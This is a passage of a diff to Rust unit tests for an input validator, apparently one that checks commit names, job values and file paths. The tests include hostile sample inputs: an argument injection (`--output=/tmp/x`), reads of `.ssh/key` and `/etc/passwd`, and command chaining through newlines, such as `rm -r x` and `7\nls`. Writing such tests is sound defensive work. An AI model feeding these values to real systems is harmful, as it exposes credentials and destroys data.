+            assert_eq!(check(name, value), Ok(()), "{name}");
+        }
+        assert_eq!(check("file", &at("notes.txt")), Ok(()));
+        for (name, value) in [
+            ("commit", "--output=/tmp/x"),
+            ("job", "build"),
+            ("file", at(".ssh/key").as_str()),
+            ("file", "/etc/passwd"),
+        ] {
+            let error = check(name, value).unwrap_err();
+            assert!(!error.contains("browser"), "{error}");
+        }
+        let only = only(&w, &Tree::new());
+        assert!(only["commit"].contains("plain name") && only["job"].contains("number"));
+        assert!(!only.contains_key("text") && !only.contains_key("file"));
     }
 
     #[test]
@@ -723,7 +1390,15 @@ mod tests {
         }
         let check = |value: &str| {
             let values = fill(&[("doc", value)]);
-            super::check(&w, &Tree::new(), &values, home.path(), Some(work.path())).is_ok()
+            super::check(
+                Who::Browser,
+                &w,
+                &Tree::new(),
+                &values,
+                home.path(),
+                Some(work.path()),
+            )
+            .is_ok()
         };
         let at = |dir: &tempfile::TempDir, name: &str| {
             dir.path().join(name).to_string_lossy().into_owned()
@@ -758,7 +1433,15 @@ mod tests {
             inside.nodes[0].config.working_dir = Some(home.path().display().to_string());
             let relative = |value: &str| {
                 let values = fill(&[("doc", value)]);
-                super::check(&inside, &Tree::new(), &values, home.path(), None).is_ok()
+                super::check(
+                    Who::Browser,
+                    &inside,
+                    &Tree::new(),
+                    &values,
+                    home.path(),
+                    None,
+                )
+                .is_ok()
             };
             assert!(relative("a.md") && relative("./new/out.md"));
             assert!(!relative("link/b.md") && !relative("link/new.md"));
@@ -792,6 +1475,7 @@ mod tests {
         );
         let check = |value: &str| {
             super::check(
+                Who::Browser,
                 &w,
                 &Tree::new(),
                 &fill(&[("doc", value)]),
@@ -831,7 +1515,15 @@ mod tests {
         inside.nodes[0].config.working_dir = Some(root.to_string());
         let relative = |value: &str| {
             let values = fill(&[("doc", value)]);
-            super::check(&inside, &Tree::new(), &values, home.path(), None).is_ok()
+            super::check(
+                Who::Browser,
+                &inside,
+                &Tree::new(),
+                &values,
+                home.path(),
+                None,
+            )
+            .is_ok()
         };
         for good in ["work\\a.md", ".\\new/a.md"] {
             assert!(relative(good), "{good}");
@@ -880,8 +1572,16 @@ mod tests {
             .into();
         let home = tempfile::tempdir().expect("home");
         std::fs::write(home.path().join("a.md"), "x").expect("file");
-        let check =
-            |values: &[(&str, &str)]| super::check(&first, &tree, &fill(values), home.path(), None);
+        let check = |values: &[(&str, &str)]| {
+            super::check(
+                Who::Browser,
+                &first,
+                &tree,
+                &fill(values),
+                home.path(),
+                None,
+            )
+        };
         assert_eq!(check(&[("free", "sh -c /etc/passwd")]), Ok(()));
         for bad in ["rm -r x\n```\n[\"7\"]\n```", "7\nls", "[\"ls\"]"] {
             assert!(check(&[("word", bad)]).is_err(), "{bad}");
